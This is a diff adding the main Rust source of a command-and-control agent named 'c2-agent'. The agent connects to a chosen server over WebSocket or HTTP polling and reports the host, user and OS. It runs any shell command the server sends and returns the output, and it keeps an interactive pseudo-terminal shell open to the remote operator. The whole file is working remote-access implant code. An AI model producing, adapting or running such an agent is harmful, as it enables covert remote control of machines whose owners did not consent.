@@ -1,0 +1,466 @@
+use std::sync::atomic::{AtomicBool, Ordering};
+use std::sync::{Arc, Mutex};
+use std::time::Duration;
+
+use c2_agent::outbox::{Outbox, SendFn};
+use c2_agent::shell_batch::{BatchShell, BatchState};
+use c2_agent::shell_pty::{DataCallback, PtyShell};
+use c2_protocol::{b64_decode, b64_encode, msg};
+use clap::Parser;
+use futures_util::{SinkExt, StreamExt};
+use serde_json::{json, Value};
+use tokio::sync::mpsc;
+use tokio::task::JoinHandle;
+use tokio_tungstenite::tungstenite::Message;
+
+#[derive(Parser)]
+struct Args {
+    #[arg(long)]
+    server: String,
+    #[arg(long)]
+    token: Option<String>,
+    #[arg(long)]
+    id: Option<String>,
+    #[arg(long, value_delimiter = ',')]
+    tags: Vec<String>,
+}
+
+enum Event {
+    Up,
+    Down,
+    Task { id: u64, cmd: String },
+    PtyIn(Vec<u8>),
+    Resize { cols: u16, rows: u16 },
+    PtyClose,
+}
+
+struct Runtime {
+    ws_url: String,
+    http_url: String,
+    token: String,
+    agent_id: String,
+    hello: Value,
+    events: mpsc::UnboundedSender<Event>,
+    out: Arc<Mutex<Option<mpsc::UnboundedSender<Value>>>>,
+    connected: Arc<AtomicBool>,
+    ws_pending: Arc<AtomicBool>,
+    poll_cancel: Arc<AtomicBool>,
+    batch: tokio::sync::Mutex<BatchShell>,
+    pty: tokio::sync::Mutex<Option<PtyShell>>,
+    outbox: Outbox,
+}
+
+fn spawn_ws(rt: Arc<Runtime>) {
+    if rt.ws_pending.swap(true, Ordering::SeqCst) {
+        return;
+    }
+    tokio::spawn(async move {
+        let connected = tokio_tungstenite::connect_async(rt.ws_url.as_str()).await;
+        let Ok((socket, _)) = connected else {
+            rt.ws_pending.store(false, Ordering::SeqCst);
+            let _ = rt.events.send(Event::Down);
+            return;
+        };
+        let (mut sink, mut stream) = socket.split();
+        let (tx, mut rx) = mpsc::unbounded_channel::<Value>();
+        *rt.out.lock().expect("out mutex") = Some(tx);
+        rt.connected.store(true, Ordering::SeqCst);
+        rt.ws_pending.store(false, Ordering::SeqCst);
+
+        if sink
+            .send(Message::Text(rt.hello.to_string().into()))
+            .await
+            .is_err()
+        {
+            rt.connected.store(false, Ordering::SeqCst);
+            let _ = rt.events.send(Event::Down);
+            return;
+        }
+        let _ = rt.events.send(Event::Up);
+
+        loop {
+            tokio::select! {
+                outgoing = rx.recv() => {
+                    match outgoing {
+                        Some(value) => {
+                            if sink.send(Message::Text(value.to_string().into())).await.is_err() {
+                                break;
+                            }
+                        }
+                        None => break,
+                    }
+                }
+                incoming = stream.next() => {
+                    match incoming {
+                        Some(Ok(Message::Text(text))) => {
+                            if let Ok(value) = serde_json::from_str::<Value>(text.as_str()) {
+                                route_incoming(&rt, &value);
+                            }
+                        }
+                        Some(Ok(Message::Ping(payload))) => {
+                            let _ = sink.send(Message::Pong(payload)).await;
+                        }
+                        Some(Ok(Message::Pong(_))) => {}
+                        Some(Ok(Message::Close(_))) | None | Some(Err(_)) => break,
+                        _ => {}
+                    }
+                }
+            }
+        }
+
+        rt.connected.store(false, Ordering::SeqCst);
+        *rt.out.lock().expect("out mutex") = None;
+        let _ = rt.events.send(Event::Down);
+    });
+}
+
+fn route_incoming(rt: &Runtime, value: &Value) {
+    match value.get("type").and_then(Value::as_str) {
+        Some(msg::TASK) => {
+            if let (Some(id), Some(cmd)) = (
+                value.get("id").and_then(Value::as_u64),
+                value.get("cmd").and_then(Value::as_str),
+            ) {
+                let _ = rt.events.send(Event::Task {
+                    id,
+                    cmd: cmd.to_string(),
+                });
+            }
+        }
+        Some(msg::PTY_IN) => {
+            if let Some(bytes) = value
+                .get("data")
+                .and_then(Value::as_str)
+                .and_then(b64_decode)
+            {
+                let _ = rt.events.send(Event::PtyIn(bytes));
+            }
+        }
+        Some(msg::PTY_RESIZE) => {
+            if let (Some(cols), Some(rows)) = (
+                value.get("cols").and_then(Value::as_u64),
+                value.get("rows").and_then(Value::as_u64),
+            ) {
+                let _ = rt.events.send(Event::Resize {
+                    cols: cols as u16,
+                    rows: rows as u16,
+                });
+            }
+        }
+        Some(msg::PTY_CLOSE) => {
+            let _ = rt.events.send(Event::PtyClose);
+        }
+        _ => {}
+    }
+}
+
+fn start_poll(rt: Arc<Runtime>) -> JoinHandle<()> {
+    tokio::spawn(async move {
+        let client = reqwest::Client::new();
+        let (tx, mut rx) = mpsc::unbounded_channel::<Value>();
+        *rt.out.lock().expect("out mutex") = Some(tx);
+        rt.connected.store(true, Ordering::SeqCst);
+        rt.poll_cancel.store(false, Ordering::SeqCst);
+
+        let poster = {
+            let client = client.clone();
+            let base = rt.http_url.clone();
+            let token = rt.token.clone();
+            let agent_id = rt.agent_id.clone();
+            let cancel = rt.poll_cancel.clone();
+            tokio::spawn(async move {
+                while let Some(value) = rx.recv().await {
+                    if cancel.load(Ordering::SeqCst) {
+                        break;
+                    }
+                    let body = translate_outbound(&agent_id, &value);
+                    let _ = client
+                        .post(format!("{base}/result"))
+                        .bearer_auth(&token)
+                        .json(&body)
+                        .send()
+                        .await;
+                }
+            })
+        };
+
+        let heartbeat = {
+            let client = client.clone();
+            let base = rt.http_url.clone();
+            let token = rt.token.clone();
+            let hello = rt.hello.clone();
+            let agent_id = rt.agent_id.clone();
+            let cancel = rt.poll_cancel.clone();
+            tokio::spawn(async move {
+                let mut tick = tokio::time::interval(Duration::from_secs(15));
+                loop {
+                    tick.tick().await;
+                    if cancel.load(Ordering::SeqCst) {
+                        break;
+                    }
+                    let body = json!({
+                        "agent": agent_id,
+                        "host": hello.get("host").cloned().unwrap_or(Value::Null),
+                        "user": hello.get("user").cloned().unwrap_or(Value::Null),
+                        "os": hello.get("os").cloned().unwrap_or(Value::Null),
+                        "tags": hello.get("tags").cloned().unwrap_or(Value::Null),
+                    });
+                    let _ = client
+                        .post(format!("{base}/heartbeat"))
+                        .bearer_auth(&token)
+                        .json(&body)
+                        .send()
+                        .await;
+                }
+            })
+        };
+
+        while !rt.poll_cancel.load(Ordering::SeqCst) {
+            let response = client
+                .get(format!("{}/poll?agent={}", rt.http_url, rt.agent_id))
+                .bearer_auth(&rt.token)
+                .send()
+                .await;
+            if let Ok(response) = response {
+                if let Ok(value) = response.json::<Value>().await {
+                    if let Some(tasks) = value.get("tasks").and_then(Value::as_array) {
+                        for task in tasks {
+                            if let (Some(id), Some(cmd)) = (
+                                task.get("id").and_then(Value::as_u64),
+                                task.get("cmd").and_then(Value::as_str),
+                            ) {
+                                let _ = rt.events.send(Event::Task {
+                                    id,
+                                    cmd: cmd.to_string(),
+                                });
+                            }
+                        }
+                    }
+                    if let Some(chunks) = value.get("ptyIn").and_then(Value::as_array) {
+                        for chunk in chunks {
+                            if let Some(bytes) = chunk.as_str().and_then(b64_decode) {
+                                let _ = rt.events.send(Event::PtyIn(bytes));
+                            }
+                        }
+                    }
+                }
+            }
+        }
+
+        poster.abort();
+        heartbeat.abort();
+        rt.connected.store(false, Ordering::SeqCst);
+    })
+}
+
+fn translate_outbound(agent_id: &str, value: &Value) -> Value {
+    match value.get("type").and_then(Value::as_str) {
+        Some(msg::DONE) => json!({
+            "agent": agent_id,
+            "task": value.get("task").cloned().unwrap_or(Value::Null),
+            "state": value.get("state").cloned().unwrap_or(Value::Null),
+            "exitCode": value.get("exitCode").cloned().unwrap_or(Value::Null),
+            "output": value.get("output").cloned().unwrap_or(Value::Null),
+        }),
+        Some(msg::PTY_OUT) => json!({
+            "agent": agent_id,
+            "kind": "pty-out",
+            "data": value.get("data").cloned().unwrap_or(Value::Null),
+        }),
+        _ => value.clone(),
+    }
+}
+
+async fn handle_task(rt: Arc<Runtime>, id: u64, cmd: String) {
+    let mut shell = rt.batch.lock().await;
+    let result = shell.run(&cmd, id).await;
+    drop(shell);
+    let state = match result.state {
+        BatchState::Done => "done",
+        BatchState::Error => "error",
+        BatchState::Timeout => "timeout",
+    };
+    let payload = json!({
+        "type": msg::DONE,
+        "task": id,
+        "state": state,
+        "exitCode": result.exit_code,
+        "output": result.output,
+    });
+    rt.outbox.enqueue(payload.to_string());
+}
+
+fn pty_callback(rt: &Arc<Runtime>) -> DataCallback {
+    let out = rt.out.clone();
+    Arc::new(move |bytes: Vec<u8>| {
+        let value = json!({ "type": msg::PTY_OUT, "data": b64_encode(&bytes) });
+        if let Some(tx) = out.lock().expect("out mutex").clone() {
+            let _ = tx.send(value);
+        }
+    })
+}
+
+async fn pty_write(rt: &Arc<Runtime>, bytes: &[u8]) {
+    let mut guard = rt.pty.lock().await;
+    if guard.is_none() {
+        match PtyShell::spawn(120, 30, pty_callback(rt)) {
+            Ok(shell) => *guard = Some(shell),
+            Err(_) => return,
+        }
+    }
+    if let Some(shell) = guard.as_mut() {
+        shell.write(bytes);
+    }
+}
+
+async fn pty_resize(rt: &Arc<Runtime>, cols: u16, rows: u16) {
+    let mut guard = rt.pty.lock().await;
+    if guard.is_none() {
+        if let Ok(shell) = PtyShell::spawn(cols, rows, pty_callback(rt)) {
+            *guard = Some(shell);
+            return;
+        }
+    }
+    if let Some(shell) = guard.as_mut() {
+        shell.resize(cols, rows);
+    }
+}
+
+async fn pty_close(rt: &Arc<Runtime>) {
+    let mut guard = rt.pty.lock().await;
+    if let Some(mut shell) = guard.take() {
+        shell.kill();
+    }
+}
+
+#[tokio::main]
+async fn main() {
+    let args = Args::parse();
+    let token = args
+        .token
+        .or_else(|| std::env::var("C2_TOKEN").ok())
+        .filter(|value| !value.is_empty());
+    let Some(token) = token else {
+        eprintln!("usage: c2-agent --server <url> --token <t> [--id name] [--tags a,b]");
+        std::process::exit(1);
+    };
+
+    let agent_id = args
+        .id
+        .or_else(|| std::env::var("COMPUTERNAME").ok())
+        .unwrap_or_else(|| "agent".to_string());
+    let host = std::env::var("COMPUTERNAME").unwrap_or_else(|_| agent_id.clone());
+    let user = std::env::var("USERNAME").unwrap_or_else(|_| "user".to_string());
+    let hello = json!({
+        "type": msg::HELLO,
+        "token": token,
+        "id": agent_id.clone(),
+        "host": host,
+        "user": user,
+        "os": std::env::consts::OS,
+        "tags": args.tags,
+    });
+
+    let ws_url = args
+        .server
+        .replacen("http", "ws", 1)
+        .trim_end_matches('/')
+        .to_string();
+    let http_url = args
+        .server
+        .replacen("ws", "http", 1)
+        .trim_end_matches('/')
+        .to_string();
+
+    let (events, mut events_rx) = mpsc::unbounded_channel::<Event>();
+    let out: Arc<Mutex<Option<mpsc::UnboundedSender<Value>>>> = Arc::new(Mutex::new(None));
+    let send: SendFn = {
+        let out = out.clone();
+        Arc::new(move |payload: String| {
+            let out = out.clone();
+            Box::pin(async move {
+                let value: Value = serde_json::from_str(&payload).unwrap_or(Value::Null);
+                let sender = out.lock().expect("out mutex").clone();
+                match sender {
+                    Some(tx) => tx.send(value).map_err(|_| "closed".to_string()),
+                    None => Err("no-transport".to_string()),
+                }
+            })
+        })
+    };
+    let outbox = Outbox::spawn(send, Duration::from_secs(2));
+
+    let rt = Arc::new(Runtime {
+        ws_url,
+        http_url,
+        token: hello
+            .get("token")
+            .and_then(Value::as_str)
+            .unwrap_or_default()
+            .to_string(),
+        agent_id,
+        hello,
+        events,
+        out,
+        connected: Arc::new(AtomicBool::new(false)),
+        ws_pending: Arc::new(AtomicBool::new(false)),
+        poll_cancel: Arc::new(AtomicBool::new(false)),
+        batch: tokio::sync::Mutex::new(BatchShell::new()),
+        pty: tokio::sync::Mutex::new(None),
+        outbox,
+    });
+
+    if std::env::var("C2_FORCE_POLL").ok().as_deref() == Some("1") {
+        let _poll = start_poll(rt.clone());
+    } else {
+        spawn_ws(rt.clone());
+    }
+
+    let mut failures: u32 = 0;
+    let mut poll_handle: Option<JoinHandle<()>> = None;
+
+    loop {
+        tokio::select! {
+            _ = tokio::signal::ctrl_c() => {
+                pty_close(&rt).await;
+                std::process::exit(0);
+            }
+            maybe_event = events_rx.recv() => {
+                let Some(event) = maybe_event else { break };
+                match event {
+                    Event::Up => {
+                        failures = 0;
+                        rt.poll_cancel.store(true, Ordering::SeqCst);
+                        if let Some(handle) = poll_handle.take() {
+                            handle.abort();
+                        }
+                    }
+                    Event::Down => {
+                        failures += 1;
+                        if failures >= 3 && poll_handle.is_none() {
+                            poll_handle = Some(start_poll(rt.clone()));
+                        }
+                        let delay = if poll_handle.is_some() {
+                            Duration::from_secs(30)
+                        } else {
+                            Duration::from_secs(5)
+                        };
+                        let retry = rt.clone();
+                        tokio::spawn(async move {
+                            tokio::time::sleep(delay).await;
+                            if !retry.connected.load(Ordering::SeqCst) {
+                                spawn_ws(retry);
+                            }
+                        });
+                    }
+                    Event::Task { id, cmd } => {
+                        tokio::spawn(handle_task(rt.clone(), id, cmd));
+                    }
+                    Event::PtyIn(bytes) => pty_write(&rt, &bytes).await,
+                    Event::Resize { cols, rows } => pty_resize(&rt, cols, rows).await,
+                    Event::PtyClose => pty_close(&rt).await,
+                }
+            }
+        }
+    }
+}
